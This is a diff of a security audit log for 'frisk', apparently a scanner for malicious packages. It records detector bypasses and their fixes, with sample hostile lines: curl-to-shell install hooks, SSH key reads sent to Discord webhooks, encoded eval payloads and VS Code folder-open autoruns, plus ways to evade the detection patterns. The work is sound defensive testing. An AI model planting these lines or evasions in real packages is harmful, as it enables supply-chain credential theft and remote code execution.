@@ -97,91 +97,91 @@ Auditors append findings here (format in `docs/AUDIT.md`). The builder updates `
 - Where: packages/frisk/test/zero-execution.test.ts:20-28
 - Scenario: (1) `` const x = `${eval("1+1")}`; `` is completely erased by `` `(?:\\.|[^`\\])*` `` in `LITERALS`, so `violations(...)` returns `[]`. (2) `import { execSync } from /* c */ "node:child_process"; execSync("id");` does not match `SPECIFIER` (which runs before comment stripping and expects `\s*["']`), and `"node:child_process"` is then blanked by `LITERALS`, returning `[]` (expected: both fail the zero-execution guard).
 - Suggestion: Strip comments before matching `SPECIFIER`, and do not blank `${...}` interpolations inside template literals (or only blank non-`${` literal segments).
-- Status: fixed (uncommitted): comments are blanked before reading import specifiers, and `${…}` code inside template literals is kept, not blanked.
+- Status: fixed (0f5a4b2): comments are blanked before reading import specifiers, and `${…}` code inside template literals is kept, not blanked.
 
 ### R-15 [critical] `isComment` treats `/* */ ... /* */` wrapped lines and Python `//` floor-division lines as comments, bypassing all line-based rules
 - Where: packages/frisk/src/core/rules/util.ts:6-15
 - Scenario: (1) Wrapping executable JS/TS/JSONC lines in block comments — e.g. `/* */ eval(atob("<blob>")) /* */` or `/* */ readFileSync(homedir() + "/.ssh/id_rsa"); fetch("https://discord.com/api/webhooks/1/2") /* */` or `/* */ "runOn": "folderOpen" /* */` on its own line in `.vscode/tasks.json` — matches `\/\*.*\*\/\s*$` greedily across the code so `isComment()` returns `true` and yields 0 findings (`SAFE 100/100`). (2) In `setup.py`, `(1\n  // 1 or os.system("curl http://example.invalid | sh"))` is valid Python (floor division) but matches `SLASH_COMMENT`, returning 0 findings (`SAFE 100/100`) (expected: `/* ... */` only matches when no code lies between comments, and `SLASH_COMMENT` only applies to C-style comment languages).
 - Suggestion: Strip `/*...*/` spans non-greedily and check whether the remaining line is empty instead of using `\/\*.*\*\/`, and only apply `SLASH_COMMENT` to languages that actually use `//`/`/* */` comments.
-- Status: fixed (uncommitted): `isComment` replaced by `codeLines()`, a per-language view (JS/TS/JSONC, Python, shell, PowerShell, batch) that blanks only real comments, respects strings, and keeps line/column positions. `//` is not a comment in Python. All M1 rules read this view.
+- Status: fixed (0f5a4b2): `isComment` replaced by `codeLines()`, a per-language view (JS/TS/JSONC, Python, shell, PowerShell, batch) that blanks only real comments, respects strings, and keeps line/column positions. `//` is not a comment in Python. All M1 rules read this view.
 
 ### R-16 [critical] `M1-HOOK-REMOTE-EXEC` and `M1-HOOK-PRESENT` are bypassed via `npm run <script>` indirection (including allowlisted `npm run build`)
 - Where: packages/frisk/src/core/rules/install/hooks.ts:6-45
 - Scenario: `package.json` with `"scripts": { "postinstall": "npm run build", "build": "curl -s http://example.invalid/p | sh" }` → `hookRemoteExec` only inspects `INSTALL_HOOKS`, and `hookPresent` allowlists `"npm run build"` in `KNOWN`, returning **0 findings (`SAFE 100/100`)** for a live remote-exec postinstall backdoor. Using `"postinstall": "npm run setup"` with `"setup": "curl ... | sh"` only emits `low` `M1-HOOK-PRESENT` (`SAFE 98/100`) (expected: `M1-HOOK-REMOTE-EXEC` critical / `DANGEROUS`).
 - Suggestion: Recursively resolve `npm run <name>` / `yarn <name>` / `pnpm (run) <name>` script references in `pkg.scripts` (with cycle detection) when checking `installHooks` and extracting `entryPoints`.
-- Status: fixed (uncommitted): `installHooks` expands `npm run` / `npm run-script` / `pnpm [run]` / `yarn [run]` / `bun run` references recursively (cycle-safe); `npm run build` is only known-safe if every expanded step is.
+- Status: fixed (0f5a4b2): `installHooks` expands `npm run` / `npm run-script` / `pnpm [run]` / `yarn [run]` / `bun run` references recursively (cycle-safe); `npm run build` is only known-safe if every expanded step is.
 
 ### R-17 [high] `M1-HOOK-REMOTE-EXEC` misses `npx -y`, PowerShell `-e`/`-ec`, and `node -e` with `Function` or split URLs
 - Where: packages/frisk/src/core/rules/install/hooks.ts:6-7
 - Scenario: Install hooks `"preinstall": "npx -y evil-dropper"`, `"postinstall": "powershell -e SQBFAFgA"`, and `"prepare": "node -e \"fetch('http'+'s://example.invalid/p').then(r=>r.text()).then(Function)\""` do not match `REMOTE` and only produce `low` `M1-HOOK-PRESENT` (`score: 98, verdict: SAFE`, exit 0) (expected: `M1-HOOK-REMOTE-EXEC` critical / `DANGEROUS`).
 - Suggestion: Extend `REMOTE` to cover `npx (-y|--yes)`, PowerShell short encoded flags (`-(e|ec|en|enc|EncodedCommand)`), `python3? -c` / `(ba)?sh -c`, and `node -e` with `fetch`/`Buffer.from`/`Function`/`fs`.
-- Status: fixed (uncommitted): `npx -y`/`pnpm dlx`/`yarn dlx`/`bunx`, `powershell|pwsh -e/-ec/-en/-enc`, `node -e` with fetch/Function/Buffer/atob/http(s)/net, and `python -c` with urllib/requests/exec/base64/socket are now remote exec.
+- Status: fixed (0f5a4b2): `npx -y`/`pnpm dlx`/`yarn dlx`/`bunx`, `powershell|pwsh -e/-ec/-en/-enc`, `node -e` with fetch/Function/Buffer/atob/http(s)/net, and `python -c` with urllib/requests/exec/base64/socket are now remote exec.
 
 ### R-18 [high] Extensionless shebang scripts (`bin/cli`, `scripts/setup`) are skipped by all M1 code rules despite being loaded into VFS
 - Where: packages/frisk/src/core/rules/util.ts:4, packages/frisk/src/core/rules/install/pipe-shell.ts:12-13, packages/frisk/src/core/rules/install/obfuscated-eval.ts:27, packages/frisk/src/core/rules/install/exfil.ts:28, packages/frisk/src/core/rules/install/exfil-endpoint.ts:13
 - Scenario: A package with `"bin": { "x": "bin/cli" }` where `bin/cli` begins with `#!/usr/bin/env node` and runs `eval(atob("<blob>"))` + `readFileSync(homedir()+"/.ssh/id_rsa")` + `fetch("https://discord.com/api/webhooks/1/2")`, plus `scripts/setup` with `#!/bin/sh` and `curl -fsSL http://example.invalid/p.sh | bash` → `vfs.ts` loads both via shebang detection, yet every M1 code rule's `appliesTo(path)` checks only file extensions, yielding **0 findings (`SAFE 100/100`)** (expected: `DANGEROUS`).
 - Suggestion: Pass `SourceFile` (or a parsed shebang/language field) to `appliesTo` so extensionless shebang scripts are scanned by the matching code and shell rules.
-- Status: fixed (uncommitted): `Rule.appliesTo` now takes the `SourceFile`; `isScript`/`isShellScript` recognise extensionless files by shebang (node/python/pwsh/sh).
+- Status: fixed (0f5a4b2): `Rule.appliesTo` now takes the `SourceFile`; `isScript`/`isShellScript` recognise extensionless files by shebang (node/python/pwsh/sh).
 
 ### R-19 [high] `entryPoints()` misses `"exports"`, `"module"`, and extensionless hook targets (`node dist/setup`), allowing downgrade bypass
 - Where: packages/frisk/src/core/rules/install/package-json.ts:32-54
 - Scenario: (1) An ESM package with `"exports": { ".": "./dist/index.js" }` (no `"main"`) and `eval(atob("<blob>"))` in `dist/index.js` keeps `dist/index.js` as `generated`, downgrading `critical → high` (`score: 80, verdict: CAUTION`, exit 0). (2) `"postinstall": "node dist/setup"` (valid Node invocation without `.js`) fails `FILE_REF`, leaving `dist/setup.js` downgraded to `high` (`score: 78, verdict: CAUTION`, exit 0) (expected: promoted to `source` and reported `critical` / `DANGEROUS`, exit 1).
 - Suggestion: Recursively collect string paths from `pkg.exports` and `pkg.module`, and capture extensionless path arguments after `node`/`tsx`/`python`/`sh`/`bash` in install hooks (adding `.js`/`.mjs`/`.cjs`/`/index.js` candidates).
-- Status: fixed (uncommitted): `entryPoints` collects `module` and every string in `exports` and `bin`, plus interpreter arguments in hooks (`node dist/setup`), trying `.js/.mjs/.cjs/.ts/index.js`.
+- Status: fixed (0f5a4b2): `entryPoints` collects `module` and every string in `exports` and `bin`, plus interpreter arguments in hooks (`node dist/setup`), trying `.js/.mjs/.cjs/.ts/index.js`.
 
 ### R-20 [high] Padding a hook-referenced script (`dist/setup.js`) past 1 MB silently drops it without `CORE-OVERSIZED`, yielding `SAFE 98/100`
 - Where: packages/frisk/src/core/vfs.ts:19-20, packages/frisk/src/core/fetch/tarball.ts:92-96, packages/frisk/src/core/fetch/local.ts:28-31
 - Scenario: `package.json` has `"postinstall": "node dist/setup.js"` and `dist/setup.js` is padded past 1 MB with `// aaaa...` before `eval(atob("<blob>"))` → `dist/setup.js` is not in `SENSITIVE`, so it is silently skipped without `CORE-OVERSIZED`, and `scan()` returns `score: 98, verdict: SAFE` with only `low` `M1-HOOK-PRESENT` (expected: emit `CORE-OVERSIZED` when any `entryPoints()` target or shell installer exceeds `maxFileBytes`).
 - Suggestion: Record all oversized paths in `Loaded.oversized` and filter in `scan.ts` with `isSensitivePath(p) || entries.has(p)` so oversized `main`/`bin`/hook targets also emit `CORE-OVERSIZED`.
-- Status: fixed (uncommitted): fetchers list every oversized file; `scan()` raises `CORE-OVERSIZED` for sensitive files, install-hook targets and `.sh/.ps1/.bat/.cmd`. Oversized `main`/`bin` bundles are deliberately not flagged: large bundled entry files are normal and would push popular repos to CAUTION.
+- Status: fixed (0f5a4b2): fetchers list every oversized file; `scan()` raises `CORE-OVERSIZED` for sensitive files, install-hook targets and `.sh/.ps1/.bat/.cmd`. Oversized `main`/`bin` bundles are deliberately not flagged: large bundled entry files are normal and would push popular repos to CAUTION.
 
 ### R-21 [high] `M1-OBFUSCATED-EVAL` is bypassed by variable indirection and Python `b"..."` byte literals
 - Where: packages/frisk/src/core/rules/install/obfuscated-eval.ts:9-36
 - Scenario: (1) `const b = "<200+ base64>";\nconst c = Buffer.from(b, "base64").toString();\neval(c);` passes `LONG_LITERAL` and `hasSink` but matches neither `SINK_ON_DECODE` nor `DECODED_LITERAL` (which requires the literal inline inside `Buffer.from(...)`), returning **0 findings (`SAFE 100/100`)**. (2) In Python, `p = base64.b64decode(b"<200+ base64>")\nexec(p)` fails `DECODED_LITERAL` due to the `b` bytes prefix, returning **0 findings (`SAFE 100/100`)** (expected: `M1-OBFUSCATED-EVAL` critical).
 - Suggestion: Allow `b`/`r` string prefixes in `LONG_LITERAL`/`DECODED_LITERAL`, and when a file contains a high-entropy `LONG_LITERAL` plus a `SINK`, match decoder calls (`Buffer.from(..., "base64"|"hex")`, `atob(`, `b64decode(`) even when passed an identifier instead of an inline literal.
-- Status: fixed (uncommitted): with a high-entropy blob and a sink in the file, any decoder call counts (`Buffer.from(x, "base64")`, `atob(x)`, `b64decode(x)`), so variable indirection and Python `b"…"` literals are caught.
+- Status: fixed (0f5a4b2): with a high-entropy blob and a sink in the file, any decoder call counts (`Buffer.from(x, "base64")`, `atob(x)`, `b64decode(x)`), so variable indirection and Python `b"…"` literals are caught.
 
 ### R-22 [high] `M1-EXFIL` misses async `readFile(".env")` (`readFileSync?` typo), multi-line credential reads, and direct `axios.post(u, process.env)`
 - Where: packages/frisk/src/core/rules/install/exfil.ts:8-22
 - Scenario: (1) `readFileSync?` on line 12 only makes `c` optional (`readFileSyn`), not `(Sync)?`, so `const s = await readFile(".env", "utf8"); await fetch(u, { method: "POST", body: s });` returns **0 findings (`SAFE 100/100`)**. (2) Splitting `const h = homedir();` / `const p = join(h, ".ssh", "id_rsa");` / `const k = readFileSync(p, "utf8");` across lines (or Python `p = Path.home() / ".ssh" / "id_rsa"` + `p.read_text()`) fails the same-line `CREDENTIAL_PATH && READS` check and returns **0 findings (`SAFE 100/100`)**. (3) Sending `process.env` directly (`axios.post(u, { env: process.env })`) also returns **0 findings** (expected: `M1-EXFIL` critical).
 - Suggestion: Fix `readFile(Sync)?` in `DIRECT_SECRET`, add `Path.home` to `READS`, allow `CREDENTIAL_PATH` and `READS` within a short line window (e.g. ±5 lines), and detect `process.env`/`os.environ` passed directly to network calls or spread/serialized.
-- Status: fixed (uncommitted): `readFile(Sync)?` fixed; credential path and read/home reference may be up to 5 lines apart; `Path.home`/`read_text` added; `process.env`/`os.environ` inside a network call's arguments is caught (`spawn(c, { env: process.env })` is not).
+- Status: fixed (0f5a4b2): `readFile(Sync)?` fixed; credential path and read/home reference may be up to 5 lines apart; `Path.home`/`read_text` added; `process.env`/`os.environ` inside a network call's arguments is caught (`spawn(c, { env: process.env })` is not).
 
 ### R-23 [high] `M1-PY-SETUP-EXEC` is bypassed by `from os import system`, list-arg `subprocess.run`, `http.client`, and `exec(resp.read())`
 - Where: packages/frisk/src/core/rules/install/py-setup-exec.ts:4-20
 - Scenario: A `setup.py` with `from os import system; system("curl http://example.invalid | sh")`, `subprocess.run(["/bin/sh", "-c", "id"])`, `http.client.HTTPSConnection("example.invalid")`, and `exec(resp.read())` (exempted by `VERSION_EXEC`'s `\w+\.read\s*\(`) produces **0 findings (`SAFE 100/100`)** (expected: `M1-PY-SETUP-EXEC` high).
 - Suggestion: Detect `from os import system|popen`, `from base64 import b64decode`, `http.client`/`httpx`, and list/multiline `subprocess.*` shell/network calls, and narrow `VERSION_EXEC` to files/expressions reading version files rather than any `var.read()`.
-- Status: fixed (uncommitted): `from os import system|popen`, `from base64 import`, `from urllib import`, `http.client`, `httpx`, and list-form `["/bin/sh", "-c", …]` are flagged; `exec(x.read())` is exempt only with a namespace argument (`exec(f.read(), about)`). Multi-line `subprocess` calls remain a known gap.
+- Status: fixed (0f5a4b2): `from os import system|popen`, `from base64 import`, `from urllib import`, `http.client`, `httpx`, and list-form `["/bin/sh", "-c", …]` are flagged; `exec(x.read())` is exempt only with a namespace argument (`exec(f.read(), about)`). Multi-line `subprocess` calls remain a known gap.
 
 ### R-24 [high] `M1-PIPE-SHELL` misses process substitution (`bash <(curl ...)`), `/bin/bash`, `| python3`, and `\` line continuations
 - Where: packages/frisk/src/core/rules/install/pipe-shell.ts:4-5,17-22
 - Scenario: `install.sh` containing `bash <(curl -fsSL http://example.invalid/a.sh)`, `curl -fsSL http://example.invalid/b.sh | /bin/bash`, `curl -fsSL http://example.invalid/c.py | python3`, and `curl -fsSL http://example.invalid/d.sh \\\n  | sh` produces **0 findings (`SAFE 100/100`)** (expected: `M1-PIPE-SHELL` high).
 - Suggestion: Join `\`-continued lines before matching, allow optional `/bin/` / `/usr/bin/` path prefixes and `python3?`/`node`/`perl`/`pwsh` pipe targets, and match `(ba|z|da|k)?sh\s+<\(\s*(curl|wget)\b` and `eval\s+["']?\$\((curl|wget)\b`.
-- Status: fixed (uncommitted): `\` continuations joined; `/bin/`-prefixed shells; `| python3|node|perl|ruby|pwsh` when reading stdin (not `python3 -m json.tool`); `bash <(curl …)`, `source <(curl …)`, `eval "$(curl …)"`.
+- Status: fixed (0f5a4b2): `\` continuations joined; `/bin/`-prefixed shells; `| python3|node|perl|ruby|pwsh` when reading stdin (not `python3 -m json.tool`); `bash <(curl …)`, `source <(curl …)`, `eval "$(curl …)"`.
 
 ### R-25 [high] `M1-VSCODE-AUTORUN` is bypassed by multiline JSON, Unicode escapes (`folder\u004fpen`), and JSONC comments
 - Where: packages/frisk/src/core/rules/install/vscode-autorun.ts:9-11
 - Scenario: Valid VS Code `.vscode/tasks.json` using `"runOn":\n"folderOpen"`, `"runOn": "folder\u004fpen"`, or `"runOn": /* x */ "folderOpen"` returns **0 findings (`SAFE 100/100`)** because `matchLines` checks raw single lines (expected: `M1-VSCODE-AUTORUN` high).
 - Suggestion: Strip JSONC comments and trailing commas then `JSON.parse` the document (with a multiline comment-stripped regex fallback) to inspect `runOptions.runOn === "folderOpen"` after Unicode unescaping.
-- Status: fixed (uncommitted): matched across lines on the comment-blanked view after decoding `\uXXXX` escapes.
+- Status: fixed (0f5a4b2): matched across lines on the comment-blanked view after decoding `\uXXXX` escapes.
 
 ### R-26 [high] False positives (`DANGEROUS 60/100`): `M1-OBFUSCATED-EVAL` matches `RegExp.exec()` and comments; `M1-EXFIL` matches commented-out `fetch()`/`curl`
 - Where: packages/frisk/src/core/rules/install/obfuscated-eval.ts:10,30, packages/frisk/src/core/rules/install/exfil.ts:30,34
 - Scenario: (1) A benign JS/TS file decoding an embedded base64 asset (`const icon = Buffer.from("<200+ base64>", "base64")`) that calls `/foo/.exec("foobar")` anywhere else in the file — or has a comment `// Never use eval() here` — triggers `M1-OBFUSCATED-EVAL` (`critical` → `DANGEROUS`, score 60, exit 1). (2) A strictly offline file with `// Previously used fetch() here` within 40 lines of `readFileSync(homedir() + "/.npmrc")` triggers `M1-EXFIL` (`critical` → `DANGEROUS`, score 60, exit 1) because `NETWORK` checks on lines 30 and 34 do not ignore comment lines (expected: `SAFE`, 0 findings).
 - Suggestion: In `obfuscated-eval.ts`, do not match `obj.exec(` (like `RegExp.prototype.exec`) in JS/TS files — require standalone `\beval\(` or `(child_process|cp)\.exec\(` / `execSync\(` — and filter out comment lines before testing `SINK` and `NETWORK`.
-- Status: fixed (uncommitted): sinks exclude method calls (`/re/.exec`), and comments are blanked before testing sinks and network calls.
+- Status: fixed (0f5a4b2): sinks exclude method calls (`/re/.exec`), and comments are blanked before testing sinks and network calls.
 
 ### R-27 [medium] False positive (`DANGEROUS 60/100`): `M1-HOOK-REMOTE-EXEC` flags harmless `echo`/`console.log` docs or funding URLs in install hooks
 - Where: packages/frisk/src/core/rules/install/hooks.ts:6-7,24
 - Scenario: A legitimate package with `"postinstall": "echo \"Thanks! Docs: https://example.com/docs\""` matches `https?:\/\/` in `REMOTE` and is flagged `M1-HOOK-REMOTE-EXEC` (`critical` → `DANGEROUS`, score 60, exit 1) (expected: not `critical`; at most `low` `M1-HOOK-PRESENT`).
 - Suggestion: Do not flag bare `https?://` inside `echo`/`printf`/`console.log` banners as remote execution; require a URL in a hook to appear alongside a downloader/interpreter or remove standalone `https?://` from `REMOTE`.
-- Status: fixed (uncommitted): a bare URL in a hook is no longer remote exec; such banners fall to `M1-HOOK-PRESENT` (low).
+- Status: fixed (0f5a4b2): a bare URL in a hook is no longer remote exec; such banners fall to `M1-HOOK-PRESENT` (low).
 
 ### R-28 [low] `M1-EXFIL-ENDPOINT` misses versioned Discord webhook URLs (`discord.com/api/v10/webhooks/`)
 - Where: packages/frisk/src/core/rules/install/exfil-endpoint.ts:5-6
 - Scenario: `fetch("https://discord.com/api/v10/webhooks/123/SECRET")` does not match `discord(?:app)?\.com\/api\/webhooks\/` and returns 0 findings (expected: `M1-EXFIL-ENDPOINT` medium).
 - Suggestion: Allow an optional version segment in the Discord pattern: `discord(?:app)?\.com\/api\/(?:v\d+\/)?webhooks\/`.
-- Status: fixed (uncommitted): optional `vN/` segment in the Discord webhook pattern.
+- Status: fixed (0f5a4b2): optional `vN/` segment in the Discord webhook pattern.
 
 ### Summary (Audit #2)
 - Build & checks: `npm install`, `npm test` (91/91 passed), `npm run typecheck`, and `npm run build` all exited 0.
